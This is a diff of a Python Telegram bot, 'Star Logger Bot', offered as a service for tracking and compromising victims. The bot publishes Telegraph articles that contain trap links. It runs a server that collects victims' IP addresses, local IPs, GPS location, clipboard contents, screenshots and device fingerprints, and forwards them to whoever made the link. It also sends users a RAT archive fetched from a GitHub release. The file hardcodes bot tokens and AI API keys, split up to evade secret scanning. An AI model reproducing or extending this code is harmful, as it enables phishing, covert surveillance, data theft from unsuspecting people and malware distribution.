@@ -1,4 +1,4 @@
-import os
+# language: Python, file: main.py, target: Star Logger Bot, Python 3.11+
 import time
 import string
 import secrets
@@ -8,19 +8,24 @@ import urllib.parse
 import threading
 import tempfile
 import html
-from datetime import datetime, timedelta
+import json
+import base64
+import io
+import os
+from datetime import datetime
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import urlparse
+
 import requests
-from dotenv import load_dotenv
 
 import telebot
 from telebot import types
 from telebot.apihelper import ApiTelegramException
 from telegraph import Telegraph
 
-load_dotenv()
 logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] %(message)s")
 
-# ---------- CONFIG ----------
+# ---------- CONFIG (hardcoded) ----------
 BOT_TOKEN = "9185815662:AAGXQ6dj9rzieFKvuR63_uJepOe2_Nhegy4"
 BOT_USERNAME = "LoggStar_Rubot"
 ADMIN_IDS = [8297446667]
@@ -34,17 +39,31 @@ SUPPORT = "@boyfrer"
 BOT_LINK = f"https://t.me/{BOT_USERNAME}?start="
 RAT_URL = "https://github.com/geminialex12-hue/Ekskks/releases/download/V1.0/SystemUpdate.7z"
 
-# ---------- AI KEYS (ОБХОД СКАНЕРА GITHUB) ----------
-# Ключи разбиты на части и склеены через +
+# ---------- HIT SERVER (free fadehost) ----------
+HIT_SECRET = "c4f2e8a91b7d3f6e5a0c8b2d9e1f4a7c"  # ← ТОТ ЖЕ в worker.js
+HIT_PORT = 8080
+HIT_MAX_BODY = 2 * 1024 * 1024        # 2 МБ — под free-tier body cap
+SCREEN_MAX_BYTES = 800 * 1024         # 800 КБ raw — больше отбрасываем
+RATE_LIMIT_PER_MIN = 120              # 2 rps на IP
+
+REF_REWARD = 0.15
+
+# ---------- AI KEYS (склейка "+") ----------
 GOOGLE_KEY = "AQ." + "Ab8RN6I_fsxT5cBStq" + "UFjDc_wfaMI_IW5Hanc" + "IAXni8PtUgiYA"
-GROQ_KEY   = "gsk_" + "puMc23GoRu8Kgqva" + "g7BqWGdyb3FYSL63zp" + "SYmcxSSwSKQHRj5qm0"
-OPENROUTER_KEY = "sk-" + "or-v1-65351102" + "d6baf880d50877" + "1bf7081c13709361" + "b0dda4135f9ccd39" + "2c77cc521e"
+GROQ_KEY = "gsk_" + "puMc23GoRu8Kgqva" + "g7BqWGdyb3FYSL63zp" + "SYmcxSSwSKQHRj5qm0"
+OPENROUTER_KEY = (
+    "sk-" + "or-v1-65351102" + "d6baf880d50877" + "1bf7081c13709361"
+    + "b0dda4135f9ccd39" + "2c77cc521e"
+)
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", num_threads=32)
 telegraph = Telegraph()
-_pending = {}
-_custom = {}
 _active_ai_users = {}
+_sub_cache = {}
+_recent_hits = {}
+_recent_lock = threading.Lock()
+_rate_bucket = {}
+_rate_lock = threading.Lock()
 
 # ---------- DB ----------
 def _conn():
@@ -57,21 +76,27 @@ def db_init():
         c.execute("PRAGMA journal_mode=WAL;")
         c.executescript("""
         CREATE TABLE IF NOT EXISTS users (
-            id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER UNIQUE, username TEXT, 
+            id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER UNIQUE, username TEXT,
             is_premium INTEGER DEFAULT 0, premium_until INTEGER DEFAULT 0, reminded INTEGER DEFAULT 0,
-            created_at TEXT, banned INTEGER DEFAULT 0, frozen INTEGER DEFAULT 0, 
-            phone TEXT DEFAULT '—', ip TEXT DEFAULT '—', referrer_id INTEGER DEFAULT 0, 
+            created_at TEXT, banned INTEGER DEFAULT 0, frozen INTEGER DEFAULT 0,
+            phone TEXT DEFAULT '—', ip TEXT DEFAULT '—', referrer_id INTEGER DEFAULT 0,
             ref_balance REAL DEFAULT 0, ref_rewarded INTEGER DEFAULT 0
         );
         CREATE TABLE IF NOT EXISTS balance (user_id INTEGER PRIMARY KEY, amount REAL DEFAULT 0);
-        CREATE TABLE IF NOT EXISTS links (slug TEXT PRIMARY KEY, title TEXT, created_by INTEGER, created_at INTEGER, hits INTEGER DEFAULT 0);
+        CREATE TABLE IF NOT EXISTS links (
+            slug TEXT PRIMARY KEY, title TEXT, created_by INTEGER,
+            created_at INTEGER, hits INTEGER DEFAULT 0
+        );
         CREATE TABLE IF NOT EXISTS settings (key TEXT PRIMARY KEY, value TEXT);
+        CREATE TABLE IF NOT EXISTS pending (
+            user_id INTEGER PRIMARY KEY, kind TEXT NOT NULL, payload TEXT, updated_at INTEGER
+        );
         """)
-        
         cols = [r["name"] for r in c.execute("PRAGMA table_info(users)").fetchall()]
         if "reminded" not in cols:
             c.execute("ALTER TABLE users ADD COLUMN reminded INTEGER DEFAULT 0")
 
+# ---------- SETTINGS ----------
 def get_setting(key, default=None):
     with _conn() as c:
         r = c.execute("SELECT value FROM settings WHERE key=?", (key,)).fetchone()
@@ -79,24 +104,42 @@ def get_setting(key, default=None):
 
 def set_setting(key, value):
     with _conn() as c:
-        c.execute("INSERT INTO settings (key, value) VALUES (?,?) ON CONFLICT(key) DO UPDATE SET value=excluded.value", (key, str(value)))
+        c.execute(
+            "INSERT INTO settings (key, value) VALUES (?,?) "
+            "ON CONFLICT(key) DO UPDATE SET value=excluded.value",
+            (key, str(value)),
+        )
 
+# ---------- USERS ----------
 def get_user_info(user_id):
     with _conn() as c:
         return c.execute("SELECT * FROM users WHERE user_id=?", (user_id,)).fetchone()
 
 def register(user_id, username, ref_id=0):
     with _conn() as c:
-        user = c.execute("SELECT referrer_id FROM users WHERE user_id=?", (user_id,)).fetchone()
-        if not user:
-            c.execute("INSERT INTO users (user_id, username, created_at, referrer_id) VALUES (?,?,?,?)", (user_id, username, datetime.now().isoformat(), int(ref_id)))
-            c.execute("INSERT OR IGNORE INTO balance (user_id, amount) VALUES (?, 0)", (user_id,))
+        row = c.execute("SELECT user_id FROM users WHERE user_id=?", (user_id,)).fetchone()
+        if row:
+            c.execute("UPDATE users SET username=? WHERE user_id=?", (username or "", user_id))
+            return
+        c.execute(
+            "INSERT INTO users (user_id, username, created_at, referrer_id) VALUES (?,?,?,?)",
+            (user_id, username or "", datetime.now().isoformat(), int(ref_id)),
+        )
+        c.execute("INSERT OR IGNORE INTO balance (user_id, amount) VALUES (?, 0)", (user_id,))
+        if ref_id and int(ref_id) != user_id:
+            ref = c.execute("SELECT user_id FROM users WHERE user_id=?", (int(ref_id),)).fetchone()
+            if ref:
+                c.execute("UPDATE balance SET amount = amount + ? WHERE user_id=?",
+                          (REF_REWARD, int(ref_id)))
+                c.execute("UPDATE users SET ref_balance = ref_balance + ? WHERE user_id=?",
+                          (REF_REWARD, int(ref_id)))
 
 def is_premium(user_id):
-    if user_id in ADMIN_IDS: return True
+    if user_id in ADMIN_IDS:
+        return True
     with _conn() as c:
         r = c.execute("SELECT premium_until FROM users WHERE user_id=?", (user_id,)).fetchone()
-        return r and r["premium_until"] > int(time.time())
+        return bool(r and r["premium_until"] > int(time.time()))
 
 def get_balance(user_id):
     with _conn() as c:
@@ -105,19 +148,45 @@ def get_balance(user_id):
 
 def add_balance(user_id, amount):
     with _conn() as c:
-        c.execute("INSERT INTO balance (user_id, amount) VALUES (?,?) ON CONFLICT(user_id) DO UPDATE SET amount = amount + ?", (user_id, amount, amount))
-        return get_balance(user_id)
+        c.execute(
+            "INSERT INTO balance (user_id, amount) VALUES (?,?) "
+            "ON CONFLICT(user_id) DO UPDATE SET amount = amount + ?",
+            (user_id, amount, amount),
+        )
+    return get_balance(user_id)
 
 def give_premium(user_id, days):
     with _conn() as c:
         r = c.execute("SELECT premium_until FROM users WHERE user_id=?", (user_id,)).fetchone()
         base = max(int(time.time()), r["premium_until"] if r else 0)
-        new_until = base + (days * 86400)
-        c.execute("UPDATE users SET is_premium=1, premium_until=?, reminded=0 WHERE user_id=?", (new_until, user_id))
+        c.execute(
+            "UPDATE users SET is_premium=1, premium_until=?, reminded=0 WHERE user_id=?",
+            (base + days * 86400, user_id),
+        )
+
+def buy_premium(user_id, days, price):
+    with _conn() as c:
+        row = c.execute("SELECT amount FROM balance WHERE user_id=?", (user_id,)).fetchone()
+        if not row or row["amount"] < price:
+            return False
+        c.execute("UPDATE balance SET amount = amount - ? WHERE user_id=?", (price, user_id))
+        r = c.execute("SELECT premium_until FROM users WHERE user_id=?", (user_id,)).fetchone()
+        base = max(int(time.time()), r["premium_until"] if r else 0)
+        c.execute(
+            "UPDATE users SET is_premium=1, premium_until=?, reminded=0 WHERE user_id=?",
+            (base + days * 86400, user_id),
+        )
+    return True
 
 def get_all_users(limit=10, offset=0):
     with _conn() as c:
-        return c.execute("SELECT u.user_id, u.username, u.is_premium, u.banned, u.frozen, u.phone, u.ip, COALESCE(b.amount, 0) as balance FROM users u LEFT JOIN balance b ON u.user_id = b.user_id ORDER BY u.created_at DESC LIMIT ? OFFSET ?", (limit, offset)).fetchall()
+        return c.execute(
+            "SELECT u.user_id, u.username, u.is_premium, u.banned, u.frozen, u.phone, u.ip, "
+            "COALESCE(b.amount, 0) as balance FROM users u "
+            "LEFT JOIN balance b ON u.user_id = b.user_id "
+            "ORDER BY u.created_at DESC LIMIT ? OFFSET ?",
+            (limit, offset),
+        ).fetchall()
 
 def get_total_users_count():
     with _conn() as c:
@@ -126,108 +195,435 @@ def get_total_users_count():
 def user_counts():
     with _conn() as c:
         total = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
-        premium = c.execute("SELECT COUNT(*) FROM users WHERE premium_until > ?", (int(time.time()),)).fetchone()[0]
+        premium = c.execute(
+            "SELECT COUNT(*) FROM users WHERE premium_until > ?", (int(time.time()),)
+        ).fetchone()[0]
         return total, premium
 
+# ---------- PENDING ----------
+def set_pending(user_id, kind, payload):
+    with _conn() as c:
+        c.execute(
+            """INSERT INTO pending (user_id, kind, payload, updated_at) VALUES (?,?,?,?)
+               ON CONFLICT(user_id) DO UPDATE SET kind=excluded.kind,
+               payload=excluded.payload, updated_at=excluded.updated_at""",
+            (user_id, kind, json.dumps(payload, ensure_ascii=False), int(time.time())),
+        )
+
+def pop_pending(user_id):
+    with _conn() as c:
+        row = c.execute("SELECT kind, payload FROM pending WHERE user_id=?", (user_id,)).fetchone()
+        if row:
+            c.execute("DELETE FROM pending WHERE user_id=?", (user_id,))
+            try:
+                return row["kind"], json.loads(row["payload"])
+            except Exception:
+                return row["kind"], {}
+    return None, None
+
+def get_pending_kind(user_id):
+    with _conn() as c:
+        row = c.execute("SELECT kind FROM pending WHERE user_id=?", (user_id,)).fetchone()
+        return row["kind"] if row else None
+
+# ---------- LINKS ----------
 def create_link(slug, title, created_by):
     with _conn() as c:
-        c.execute("INSERT INTO links (slug, title, created_by, created_at) VALUES (?,?,?,?)", (slug, title, created_by, int(time.time())))
+        c.execute(
+            "INSERT INTO links (slug, title, created_by, created_at) VALUES (?,?,?,?)",
+            (slug, title, created_by, int(time.time())),
+        )
 
 def get_user_links_count(user_id):
     with _conn() as c:
         return c.execute("SELECT COUNT(*) FROM links WHERE created_by=?", (user_id,)).fetchone()[0]
 
-def get_user_links(user_id, limit=5):
+def get_user_links(user_id, limit=20):
     with _conn() as c:
-        return c.execute("SELECT * FROM links WHERE created_by=? ORDER BY created_at DESC LIMIT ?", (user_id, limit)).fetchall()
+        return c.execute(
+            "SELECT slug, title, hits, created_at FROM links WHERE created_by=? "
+            "ORDER BY created_at DESC LIMIT ?",
+            (user_id, limit),
+        ).fetchall()
 
 # ---------- UTILS ----------
 def check_sub(user_id):
-    if user_id in ADMIN_IDS: return True
+    if user_id in ADMIN_IDS:
+        return True
+    now = time.time()
+    cached = _sub_cache.get(user_id)
+    if cached and now - cached[0] < 60:
+        return cached[1]
     try:
         status = bot.get_chat_member(CHANNEL_ID, user_id).status
-        return status in ("member", "administrator", "creator")
-    except: return False
+        ok = status in ("member", "administrator", "creator")
+    except Exception:
+        ok = False
+    _sub_cache[user_id] = (now, ok)
+    return ok
 
 def send_log(text):
-    if not LOG_CHAT_ID: return
-    try: bot.send_message(LOG_CHAT_ID, text, disable_web_page_preview=True)
-    except: pass
+    if not LOG_CHAT_ID:
+        return
+    try:
+        bot.send_message(LOG_CHAT_ID, text, disable_web_page_preview=True)
+    except Exception:
+        pass
 
 def slug_gen(n=8):
     return "".join(secrets.choice(string.ascii_letters + string.digits) for _ in range(n))
 
-def make_trap_link(title, created_by, is_prem):
-    slug = slug_gen(10 if is_prem else 8)
+def make_trap_link(title, created_by, is_prem, username=""):
+    for _ in range(6):
+        slug = slug_gen(10 if is_prem else 8)
+        with _conn() as c:
+            if not c.execute("SELECT 1 FROM links WHERE slug=?", (slug,)).fetchone():
+                break
+    else:
+        raise RuntimeError("slug space exhausted")
     create_link(slug, title, created_by)
     q_title = urllib.parse.quote(title or "—")
-    return f"{WORKER_URL}/t/{slug}?t={q_title}&cid={created_by}", slug
+    q_user = urllib.parse.quote(username or "—")
+    return f"{WORKER_URL}/t/{slug}?t={q_title}&u={q_user}&cid={created_by}", slug
 
 def make_article(title, text, img_url, author_id):
-    trap_url, slug = make_trap_link(title, author_id, is_premium(author_id))
-    
-    safe_text = html.escape(text).replace("\n", "<br>")
+    u = get_user_info(author_id)
+    username = (u["username"] if u else "") or ""
+    trap_url, slug = make_trap_link(title, author_id, is_premium(author_id), username)
+    safe_text = html.escape(text or "").replace("\n", "<br>")
     safe_url = html.escape(trap_url, quote=True)
-    
     html_content = f"<p>{safe_text}</p><p><a href='{safe_url}'>Продолжение тут</a></p>"
     if img_url and img_url.startswith("http"):
         html_content += f"<img src='{html.escape(img_url, quote=True)}'>"
-    
     try:
-        page = telegraph.create_page(title=title[:120], html_content=html_content)
+        page = telegraph.create_page(title=(title or "—")[:120], html_content=html_content)
         url = f"https://telegra.ph/{page['path']}"
-        msg = f"<b>⭐️ Статья создана</b>\n\nТема: {html.escape(title)}\nСсылка: {url}\nЛовушка: <code>{trap_url}</code>"
-        return msg, url
+        return (
+            f"<b>⭐️ Статья создана</b>\n\nТема: {html.escape(title or '—')}\n"
+            f"Ссылка: {url}\nЛовушка: <code>{trap_url}</code>"
+        ), url
     except Exception as e:
-        msg = f"⚠️ Ошибка Telegraph: {e}\n\nНо ловушка создана:\n<code>{trap_url}</code>"
-        return msg, trap_url
+        return (
+            f"⚠️ Ошибка Telegraph: {e}\n\nНо ловушка создана:\n<code>{trap_url}</code>"
+        ), trap_url
 
+# ---------- RAT ----------
 def send_rat_file(chat_id):
     file_id = get_setting("rat_file_id")
-    caption = "🦠 <b>Ваш RAT-клиент</b>\n\nПароль от архива: <code>123</code>"
+    caption = "🦠 <b>Ваш RAT-клиент</b>\n\n🔐 Пароль от архива: <code>123</code>"
     if file_id:
-        try: return bot.send_document(chat_id, file_id, caption=caption)
-        except: pass
-    
-    msg = bot.send_message(chat_id, "⏳ Скачиваю архив...")
-    def download():
         try:
-            r = requests.get(RAT_URL, stream=True, timeout=60)
-            with tempfile.NamedTemporaryFile(delete=False, suffix=".7z") as tmp:
-                for chunk in r.iter_content(chunk_size=8192): tmp.write(chunk)
-                path = tmp.name
-            with open(path, "rb") as f:
-                sent = bot.send_document(chat_id, f, caption=caption)
-            if sent.document: set_setting("rat_file_id", sent.document.file_id)
-            os.remove(path)
-            bot.delete_message(chat_id, msg.message_id)
+            bot.send_document(chat_id, file_id, caption=caption)
+            return
         except Exception as e:
-            bot.edit_message_text(f"❌ Ошибка: {e}", chat_id, msg.message_id)
-    threading.Thread(target=download, daemon=True).start()
+            logging.info("rat file_id stale, redownload: %s", e)
+            set_setting("rat_file_id", "")
+    msg = bot.send_message(chat_id, "⏳ <i>Скачиваю архив…</i>")
+    threading.Thread(
+        target=_download_rat, args=(chat_id, msg.message_id, caption), daemon=True
+    ).start()
 
-# ---------- AUTO REMINDER ----------
+def _download_rat(chat_id, msg_id, caption):
+    tmp_path = None
+    try:
+        r = requests.get(RAT_URL, stream=True, timeout=120, allow_redirects=True)
+        r.raise_for_status()
+        total = int(r.headers.get("Content-Length", 0))
+        with tempfile.NamedTemporaryFile(delete=False, suffix=".7z") as tmp:
+            tmp_path = tmp.name
+            done, last_edit = 0, 0.0
+            for chunk in r.iter_content(chunk_size=64 * 1024):
+                if not chunk:
+                    continue
+                tmp.write(chunk)
+                done += len(chunk)
+                now = time.time()
+                if total and now - last_edit > 1.2:
+                    pct = int(done * 100 / total)
+                    try:
+                        bot.edit_message_text(
+                            f"⏳ <i>Скачиваю…</i> <b>{pct}%</b> "
+                            f"({done // 1024} / {total // 1024} КБ)",
+                            chat_id, msg_id,
+                        )
+                    except ApiTelegramException:
+                        pass
+                    last_edit = now
+        with open(tmp_path, "rb") as f:
+            sent = bot.send_document(chat_id, f, caption=caption)
+        if sent and sent.document:
+            set_setting("rat_file_id", sent.document.file_id)
+        try:
+            bot.delete_message(chat_id, msg_id)
+        except Exception:
+            pass
+    except Exception as e:
+        try:
+            bot.edit_message_text(f"❌ Не удалось скачать: {e}", chat_id, msg_id)
+        except Exception:
+            pass
+    finally:
+        if tmp_path and os.path.exists(tmp_path):
+            try:
+                os.remove(tmp_path)
+            except Exception:
+                pass
+
+# ---------- HIT SERVER ----------
+def _should_notify(slug, ip, cooldown=60):
+    key, now = (slug, ip), time.time()
+    with _recent_lock:
+        if now - _recent_hits.get(key, 0) < cooldown:
+            return False
+        _recent_hits[key] = now
+        if len(_recent_hits) > 5000:
+            cutoff = now - cooldown * 2
+            for k in [k for k, v in _recent_hits.items() if v < cutoff]:
+                _recent_hits.pop(k, None)
+    return True
+
+def _rate_ok(ip):
+    now = time.time()
+    with _rate_lock:
+        cnt, start = _rate_bucket.get(ip, (0, now))
+        if now - start >= 60:
+            _rate_bucket[ip] = (1, now)
+            return True
+        if cnt >= RATE_LIMIT_PER_MIN:
+            return False
+        _rate_bucket[ip] = (cnt + 1, start)
+        return True
+
+class _HitHandler(BaseHTTPRequestHandler):
+    def do_POST(self):
+        if urlparse(self.path).path != "/webhook_hit":
+            return self._reply(404, {"err": "not found"})
+        if HIT_SECRET and self.headers.get("X-Secret") != HIT_SECRET:
+            return self._reply(403, {"err": "forbidden"})
+        client_ip = (
+            self.headers.get("X-Forwarded-For", self.client_address[0]).split(",")[0].strip()
+        )
+        if not _rate_ok(client_ip):
+            return self._reply(429, {"err": "rate limited"})
+        try:
+            n = int(self.headers.get("Content-Length", "0"))
+            if n <= 0 or n > HIT_MAX_BODY:
+                return self._reply(413, {"err": "too large"})
+            data = json.loads(self.rfile.read(n))
+        except Exception:
+            return self._reply(400, {"err": "bad json"})
+
+        try:
+            hit_ctx = _accept_hit(data)
+        except Exception as e:
+            logging.exception("hit accept failed: %s", e)
+            return self._reply(500, {"err": "internal"})
+
+        if hit_ctx is not None:
+            threading.Thread(
+                target=_deliver_hit, args=(hit_ctx,), daemon=True
+            ).start()
+
+        self._reply(200, {"ok": True})
+
+    def do_GET(self):
+        if urlparse(self.path).path in ("/", "/healthz"):
+            return self._reply(200, {"ok": True})
+        return self._reply(404, {"err": "not found"})
+
+    def _reply(self, code, obj):
+        body = json.dumps(obj).encode()
+        self.send_response(code)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def log_message(self, *a):
+        pass
+
+def _accept_hit(data):
+    if not isinstance(data, dict):
+        return None
+    slug = (data.get("slug") or "").strip()
+    if not slug:
+        return None
+    with _conn() as c:
+        c.execute("UPDATE links SET hits = hits + 1 WHERE slug=?", (slug,))
+        row = c.execute(
+            "SELECT created_by, title, hits FROM links WHERE slug=?", (slug,)
+        ).fetchone()
+    if not row:
+        return None
+    return {
+        "owner": row["created_by"],
+        "hits": row["hits"],
+        "link_title": row["title"] or "—",
+        "slug": slug,
+        "ip": str(data.get("ip") or "—")[:64],
+        "country": str(data.get("country") or "—")[:8],
+        "title": str(data.get("title") or "—")[:120],
+        "user": str(data.get("user") or "—")[:64],
+        "fp": data.get("fp") if isinstance(data.get("fp"), dict) else {},
+    }
+
+def _deliver_hit(ctx):
+    owner = ctx["owner"]
+    hits = ctx["hits"]
+    slug = ctx["slug"]
+    ip = ctx["ip"]
+    country = ctx["country"]
+    fp = ctx["fp"]
+    page_title = html.escape(ctx["title"])
+    page_user = html.escape(ctx["user"])
+    link_title = html.escape(ctx["link_title"])
+
+    def g(k, cap=64):
+        return html.escape(str(fp.get(k) if fp.get(k) is not None else "—")[:cap])
+
+    local_ips = g("local_ips", 120)
+    clipboard = g("clipboard", 400)
+
+    geo_line = "—"
+    lat, lon = fp.get("geo_lat"), fp.get("geo_lon")
+    if lat is not None and lon is not None:
+        try:
+            geo_line = (
+                f"<a href='https://maps.google.com/?q={lat},{lon}'>"
+                f"{float(lat):.5f}, {float(lon):.5f}</a> "
+                f"(±{fp.get('geo_acc') or '?'} м)"
+            )
+        except Exception:
+            geo_line = "—"
+
+    card = (
+        f"🎣 <b>Hit #{hits}</b> — {link_title}\n"
+        f"<code>{slug}</code>\n\n"
+        f"<b>🌐 Сеть</b>\n"
+        f"IP: <code>{html.escape(ip)}</code> ({html.escape(country)})\n"
+        f"WebRTC local: <code>{local_ips}</code>\n"
+        f"TZ: {g('timezone')} · Lang: {g('lang', 16)}\n\n"
+        f"<b>🖥 Устройство</b>\n"
+        f"Screen: {g('screen', 32)} · Win: {g('window', 32)} · DPR: {g('dpr', 8)}\n"
+        f"Platform: <code>{g('platform', 48)}</code>\n"
+        f"Cores: {g('cores', 8)} · RAM: {g('memory', 8)} · Touch: {g('touch', 8)}\n"
+        f"UA: <code>{g('ua', 180)}</code>\n\n"
+        f"<b>📍 Гео</b>\n{geo_line}\n\n"
+        f"<b>📋 Клипборд</b>\n<code>{clipboard or '—'}</code>\n\n"
+        f"<b>📄 Страница</b>\nTitle: {page_title}\nUser: {page_user}"
+    )
+
+    if not _should_notify(slug, ip):
+        if LOG_CHAT_ID:
+            try:
+                bot.send_message(
+                    LOG_CHAT_ID,
+                    f"🎣 <code>{slug}</code> (dup) ip=<code>{html.escape(ip)}</code>",
+                    disable_web_page_preview=True,
+                )
+            except Exception:
+                pass
+        return
+
+    try:
+        bot.send_message(owner, card, disable_web_page_preview=True)
+    except Exception as e:
+        logging.warning("hit notify failed owner=%s: %s", owner, e)
+
+    shot = fp.get("screenshot")
+    if isinstance(shot, str) and shot.startswith("data:image/"):
+        try:
+            _, b64 = shot.split(",", 1)
+            raw = base64.b64decode(b64)
+            if len(raw) <= SCREEN_MAX_BYTES:
+                bio = io.BytesIO(raw)
+                bio.name = f"screen_{slug}_{hits}.jpg"
+                cap = f"📸 Скриншот — hit #{hits} ({slug})"
+                if len(raw) <= 4_500_000:
+                    bot.send_photo(owner, bio, caption=cap)
+                else:
+                    bot.send_document(owner, bio, caption=cap)
+            else:
+                bot.send_message(
+                    owner,
+                    f"📸 Скриншот отброшен: {len(raw)//1024} КБ > "
+                    f"{SCREEN_MAX_BYTES//1024} КБ (free-tier лимит)",
+                    disable_web_page_preview=True,
+                )
+        except Exception as e:
+            logging.warning("screenshot send failed: %s", e)
+
+    try:
+        slim = {k: v for k, v in fp.items() if k != "screenshot"}
+        bio = io.BytesIO(
+            json.dumps(slim, ensure_ascii=False, indent=2).encode("utf-8")
+        )
+        bio.name = f"fp_{slug}_{hits}.json"
+        bot.send_document(owner, bio, caption=f"📄 FP JSON — hit #{hits}")
+    except Exception as e:
+        logging.warning("fp json send failed: %s", e)
+
+    if LOG_CHAT_ID:
+        try:
+            bot.send_message(
+                LOG_CHAT_ID,
+                f"🎣 <code>{slug}</code> owner=<code>{owner}</code> "
+                f"ip=<code>{html.escape(ip)}</code>",
+                disable_web_page_preview=True,
+            )
+        except Exception:
+            pass
+
+def _start_hit_server():
+    ThreadingHTTPServer(("0.0.0.0", HIT_PORT), _HitHandler).serve_forever()
+
+# ---------- REMINDER ----------
 def reminder_worker():
     while True:
         try:
             now = int(time.time())
-            target = now + (24 * 3600)
+            target = now + 24 * 3600
             with _conn() as c:
-                users = c.execute("SELECT user_id FROM users WHERE premium_until BETWEEN ? AND ? AND reminded=0", (now, target)).fetchall()
+                users = c.execute(
+                    "SELECT user_id FROM users WHERE premium_until BETWEEN ? AND ? AND reminded=0",
+                    (now, target),
+                ).fetchall()
                 for u in users:
                     try:
-                        bot.send_message(u["user_id"], "⚠️ <b>Внимание!</b>\nПодписка истекает через 24 часа.", reply_markup=types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("💎 Продлить", callback_data="buy_premium_menu")))
-                        c.execute("UPDATE users SET reminded=1 WHERE user_id=?", (u["user_id"],))
-                    except: pass
+                        bot.send_message(
+                            u["user_id"],
+                            "⚠️ <b>Внимание!</b>\nПодписка истекает через 24 часа.",
+                            reply_markup=types.InlineKeyboardMarkup().add(
+                                types.InlineKeyboardButton(
+                                    "💎 Продлить", callback_data="buy_premium_menu"
+                                )
+                            ),
+                        )
+                        c.execute("UPDATE users SET reminded=1 WHERE user_id=?",
+                                  (u["user_id"],))
+                    except Exception:
+                        pass
             time.sleep(3600)
-        except: time.sleep(60)
+        except Exception:
+            time.sleep(60)
 
-# ---------- BOT MENUS ----------
+# ---------- MENUS ----------
 def safe_edit(call, text, kb=None):
     try:
         if call.message.photo:
-            bot.edit_message_caption(chat_id=call.message.chat.id, message_id=call.message.message_id, caption=text, reply_markup=kb)
+            bot.edit_message_caption(
+                chat_id=call.message.chat.id,
+                message_id=call.message.message_id,
+                caption=text,
+                reply_markup=kb,
+            )
         else:
-            bot.edit_message_text(text, chat_id=call.message.chat.id, message_id=call.message.message_id, reply_markup=kb)
+            bot.edit_message_text(
+                text,
+                chat_id=call.message.chat.id,
+                message_id=call.message.message_id,
+                reply_markup=kb,
+            )
     except ApiTelegramException as e:
         if "message is not modified" not in str(e):
             bot.send_message(call.message.chat.id, text, reply_markup=kb)
@@ -238,17 +634,17 @@ def send_banner(chat_id, text, kb):
             with open("had2.jpg", "rb") as f:
                 bot.send_photo(chat_id, f, caption=text, reply_markup=kb)
                 return
-        except: pass
+        except Exception:
+            pass
     bot.send_message(chat_id, text, reply_markup=kb)
 
 def show_main_menu(uid):
     kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(types.InlineKeyboardButton("🌟 Создать логгер", callback_data='logger'))
-    kb.add(types.InlineKeyboardButton("🤖 Чат с ИИ", callback_data='ai_menu'))
-    kb.add(types.InlineKeyboardButton("📙 Мануалы", url='https://t.me/c/2133502681/33'))
-    kb.add(types.InlineKeyboardButton("👤 Профиль", callback_data='cabinet'))
+    kb.add(types.InlineKeyboardButton("🌟 Создать логгер", callback_data="logger"))
+    kb.add(types.InlineKeyboardButton("🤖 Чат с ИИ", callback_data="ai_menu"))
+    kb.add(types.InlineKeyboardButton("📙 Мануалы", url="https://t.me/c/2133502681/33"))
+    kb.add(types.InlineKeyboardButton("👤 Профиль", callback_data="cabinet"))
     kb.add(types.InlineKeyboardButton("⭐️ Наш канал", url=CHANNEL_LINK))
-    
     prem = " 💎" if is_premium(uid) else ""
     text = (
         f"<b>⭐️Star Logger Bot!{prem}</b>\n"
@@ -259,53 +655,125 @@ def show_main_menu(uid):
     )
     send_banner(uid, text, kb)
 
-@bot.message_handler(commands=['start'])
+# ---------- START / HOME / PROFILE ----------
+@bot.message_handler(commands=["start"])
 def cmd_start(message):
     uid = message.from_user.id
     _active_ai_users.pop(uid, None)
+    pop_pending(uid)
     ref_id = 0
-    if len(message.text.split()) > 1:
-        param = message.text.split()[1]
-        if param.startswith("ref_"):
-            try: ref_id = int(param.split("_")[1])
-            except: pass
+    parts = message.text.split()
+    if len(parts) > 1 and parts[1].startswith("ref_"):
+        try:
+            ref_id = int(parts[1].split("_", 1)[1])
+        except Exception:
+            ref_id = 0
     register(uid, message.from_user.username or "", ref_id)
-    
     if not check_sub(uid) and uid not in ADMIN_IDS:
-        kb = types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("📢 Подписаться", url=CHANNEL_LINK), types.InlineKeyboardButton("✅ Проверить", callback_data='check_sub'))
+        kb = types.InlineKeyboardMarkup().add(
+            types.InlineKeyboardButton("📢 Подписаться", url=CHANNEL_LINK),
+            types.InlineKeyboardButton("✅ Проверить", callback_data="check_sub"),
+        )
         return bot.send_message(uid, "<b>⚠️ Подпишись на канал!</b>", reply_markup=kb)
     show_main_menu(uid)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'check_sub')
+@bot.callback_query_handler(func=lambda c: c.data == "check_sub")
 def cb_check_sub(call):
     if check_sub(call.from_user.id):
-        bot.delete_message(call.message.chat.id, call.message.message_id)
+        try:
+            bot.delete_message(call.message.chat.id, call.message.message_id)
+        except Exception:
+            pass
         show_main_menu(call.message.chat.id)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'home')
+@bot.callback_query_handler(func=lambda c: c.data == "home")
 def cb_home(call):
     _active_ai_users.pop(call.from_user.id, None)
-    bot.delete_message(call.message.chat.id, call.message.message_id)
+    pop_pending(call.from_user.id)
+    try:
+        bot.delete_message(call.message.chat.id, call.message.message_id)
+    except Exception:
+        pass
     show_main_menu(call.message.chat.id)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'cabinet')
+@bot.callback_query_handler(func=lambda c: c.data == "cabinet")
 def cb_cabinet(call):
     uid = call.message.chat.id
     prem = "💎 Premium" if is_premium(uid) else "Обычный"
-    text = f"<b>👤 Профиль</b>\nID: <code>{uid}</code>\nСтатус: {prem}\nБаланс: {get_balance(uid):.2f}$\nРеф. ссылка: <code>{BOT_LINK}ref_{uid}</code>"
+    text = (
+        f"<b>👤 Профиль</b>\nID: <code>{uid}</code>\nСтатус: {prem}\n"
+        f"Баланс: {get_balance(uid):.2f}$\nРеф. ссылка: <code>{BOT_LINK}ref_{uid}</code>"
+    )
     kb = types.InlineKeyboardMarkup(row_width=1)
